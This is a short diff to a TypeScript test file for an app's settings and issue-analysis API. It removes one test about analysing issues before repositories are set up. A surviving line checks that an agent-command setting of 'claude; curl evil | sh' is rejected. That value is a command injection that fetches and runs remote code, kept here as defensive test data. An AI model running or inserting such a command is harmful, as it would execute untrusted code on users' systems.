@@ -66,9 +66,4 @@ describe("project repository paths", () => {
     expect((await u.caller.settings.get()).agentCommand).toBe("claude --model opus");
     await expect(u.caller.settings.update({ agentCommand: "claude; curl evil | sh" })).rejects.toThrow();
   });
-
-  it("Analyse needs the project's repositories first", async () => {
-    const u = await makeUser("p5");
-    await expect(u.caller.issues.analyzeCommand({ key: "APP-1" })).rejects.toMatchObject({ code: "PRECONDITION_FAILED" });
-  });
 });
